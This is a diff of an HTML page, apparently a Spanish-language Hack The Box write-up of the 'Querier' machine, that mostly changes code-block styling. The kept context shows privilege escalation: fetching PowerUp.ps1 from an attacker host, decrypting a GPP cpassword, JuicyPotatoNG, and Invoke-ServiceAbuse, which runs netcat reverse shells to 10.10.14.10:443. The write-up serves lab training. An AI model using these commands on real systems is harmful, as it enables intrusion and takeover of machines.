@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -221,7 +220,7 @@ drw-rw-rw-          0  Mon Jan 28 18:26:31 2019 ..
 <a href="/hackthebox/querier/3.png" target="_blank"><div><p><img src="/hackthebox/querier/3.png"></p></div></a>
 
 <p class="plain-text">Esta define las credenciales del usuario <code class="language-plaintext highlighter-rouge">reporting</code> para conectarse a <code class="language-plaintext highlighter-rouge">MSSQL</code> y mediante una query leer el contenido de las columnas existentes en la tabla <code class="language-plaintext highlighter-rouge">volume</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="vb"><div class="highlight"><pre class="highlight">
 <code><span class="c1">Rem Attribute VBA_ModuleType=VBADocumentModule
 </span><span class="na">Option </span><span class="p">VBASupport </span><span class="mi">1</span><span class="p">
 </span><span class="c1">
@@ -432,14 +431,14 @@ PS C:\Windows\system32></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Para escalar privilegios usaremos el modulo <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1">PowerUp.ps1</a>, lo descargamos en la maquina y lo importamos a <code class="language-plaintext highlighter-rouge">powershell</code> usando el comando <code class="language-plaintext highlighter-rouge">Importe-Module</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\mssql-svc\Desktop> </span><span class="am">curl </span><span class="p">10.10.14.10/PowerUp.ps1 </span><span class="c1">-o </span><span class="p">PowerUp.ps1  
 PS C:\Users\mssql-svc\Desktop> </span><span class="am">Import-Module</span><span class="p"> .\PowerUp.ps1
 PS C:\Users\mssql-svc\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ahora para buscar formas de <code class="language-plaintext highlighter-rouge">escalar</code> invocamos el modulo y busca varias vias</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\mssql-svc\Desktop> </span><span class="am">Invoke-AllChecks</span><span class="p">
 
 Privilege   : SeImpersonatePrivilege
@@ -490,7 +489,7 @@ Check     : Cached GPP Files</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Aunque ya nos la muestra en texto claro si leemos el archivo nos muestra un archivo <code class="language-plaintext highlighter-rouge">xml</code> con un campo <code class="language-plaintext highlighter-rouge">cpassword</code> el cual podemos desencriptar con <code class="language-plaintext highlighter-rouge">gpp-decrypt</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\mssql-svc\Desktop> </span><span class="am">type </span><span class="az">'C:\ProgramData\Microsoft\Group Policy\History\{31B2F340-016D-11D2-945F-00C04FB984F9}\Machine\Preferences\Groups\Groups.xml'</span><span class="p">
 &lt?xml version="1.0" encoding="UTF-8" ?>&ltGroups clsid="{3125E937-EB16-4b4c-9934-544FC6D24D26}">
 &ltUser clsid="{DF5F1855-51E5-4d24-8B1A-D9BDE98BA1D1}" name="Administrator" image="2" changed="2019-01-28 23:12:48" uid="{CD450F70-CDB8-4948-B908-F8D038C59B6C}" userContext="0" removePolicy="0" policyApplied="1">
@@ -525,7 +524,7 @@ PS C:\Users\Administrator\Documents></span>
 <section class="post" id="extra1-administrator">
 <br><h3 class="post-title">Extra 1 - Administrator</h3><br>
 
-<p class="plain-text">Entre los privilegios del usuario <code class="language-plaintext highlighter-rouge">mssql-svc</code> esta el ya muy conocido <code class="language-plaintext highlighter-rouge">SeImpersonatePrivilege</code> que nos permite <code class="language-plaintext highlighter-rouge">suplantar</code> a cualquier usuario</p><div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<p class="plain-text">Entre los privilegios del usuario <code class="language-plaintext highlighter-rouge">mssql-svc</code> esta el ya muy conocido <code class="language-plaintext highlighter-rouge">SeImpersonatePrivilege</code> que nos permite <code class="language-plaintext highlighter-rouge">suplantar</code> a cualquier usuario</p><div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\mssql-svc\Desktop> </span><span class="am">whoami</span><span class="p"> /priv
 
 PRIVILEGES INFORMATION
@@ -544,7 +543,7 @@ PS C:\Users\mssql-svc\Desktop></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Usando <a href="https://github.com/antonioCoco/JuicyPotatoNG">JuicyPotatoNG.exe</a> podemos ejecutar mediante una <code class="language-plaintext highlighter-rouge">cmd</code> el <code class="language-plaintext highlighter-rouge">netcat.exe</code> que descargamos antes y enviar una <code class="language-plaintext highlighter-rouge">powershell</code> a nuestro host en el puerto 443</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\mssql-svc\Desktop> </span><span class="am">.\JuicyPotatoNG.exe </span><span class="c1">-t</span><span class="p"> * </span><span class="c1">-p</span><span class="p"> C:\Windows\System32\cmd.exe </span><span class="c1">-a </span><span class="az">"/c C:\ProgramData\netcat.exe 10.10.14.10 443 -e powershell"</span><span class="p">  
 PS C:\Users\mssql-svc\Desktop></span>
 </code></pre></div></div><br>
@@ -579,7 +578,7 @@ Check         : Modifiable Services</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Usando <code class="language-plaintext highlighter-rouge">Invoke-ServiceAbuse</code> indicamos el nombre del servicio <code class="language-plaintext highlighter-rouge">UsoSvc</code> y como comando ejecutaremos nuevamente <code class="language-plaintext highlighter-rouge">netcat.exe</code> para enviarnos una <code class="language-plaintext highlighter-rouge">powershell</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\mssql-svc\Desktop> </span><span class="am">Invoke-ServiceAbuse </span><span class="c1">-Name </span><span class="az">'UsoSvc' </span><span class="c1">-Command </span><span class="az">'C:\ProgramData\netcat.exe 10.10.14.10 443 -e powershell'</span><span class="p">  
 
 ServiceAbused Command
